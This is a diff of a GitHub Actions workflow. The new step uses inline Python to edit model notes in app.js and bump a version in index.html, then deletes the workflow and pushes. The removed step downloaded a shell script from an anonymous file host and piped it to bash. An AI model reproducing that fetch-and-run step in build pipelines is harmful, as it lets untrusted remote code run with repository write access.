@@ -1,4 +1,4 @@
-name: Sync docs and live links
+name: Add why notes for the remaining models
 
 on:
   push:
@@ -15,12 +15,30 @@ jobs:
       - uses: actions/checkout@v4
         with:
           ref: main
-      - name: Sync files
-        env:
-          MANIFEST_URL: https://files.catbox.moe/c6rj3s.json
-          SCRIPT_URL: https://files.catbox.moe/hqaqu6.sh
+      - name: Update model why notes
         run: |
           set -euo pipefail
-          curl -fsSL --retry 3 "$SCRIPT_URL" -o /tmp/sync.sh
-          echo "798cb142f55ab6e40c90a075dbb2e6e66bf9045a92178ccda20a3a36a3da41bf  /tmp/sync.sh" | sha256sum -c -
-          MANIFEST_URL="$MANIFEST_URL" bash /tmp/sync.sh
+          python3 - <<'PY'
+          from pathlib import Path
+          p = Path('app.js')
+          s = p.read_text()
+          old = '  "sentinel-orbit-agent": "There is no standalone public demo:'
+          new = '  "sentinel": "There is no standalone public demo:'
+          assert s.count(old) == 1
+          s = s.replace(old, new)
+          marker = '\n};\n\nconst VIEWERS = {'
+          assert s.count(marker) == 1
+          add = '\n  "tandem-sim": "The repo twin is C11 and C++20 with a switching solver, and it needs a desktop toolchain. This viewer stays because it runs a simplified lumped model of the same coupled pair with the constants from the repo, so you can drag the load, gain and link delay right here.",\n  "joint-cad-fea": "The real CAD and FEA need FreeCAD and CalculiX on a desktop. This 3D viewer stays because it uses the measured interface dimensions and masses from the repo to show the 0.200 mm foot gap and the M3 screw clash; the repo has no STEP or GLB file yet.",'
+          s = s.replace(marker, add + marker)
+          p.write_text(s)
+          idx = Path('index.html')
+          h = idx.read_text()
+          assert h.count('app.js?v=7') == 1
+          idx.write_text(h.replace('app.js?v=7', 'app.js?v=8'))
+          PY
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
+          git add app.js index.html
+          git rm .github/workflows/sync-docs.yml
+          git commit -m "Add why notes for the remaining models"
+          git push
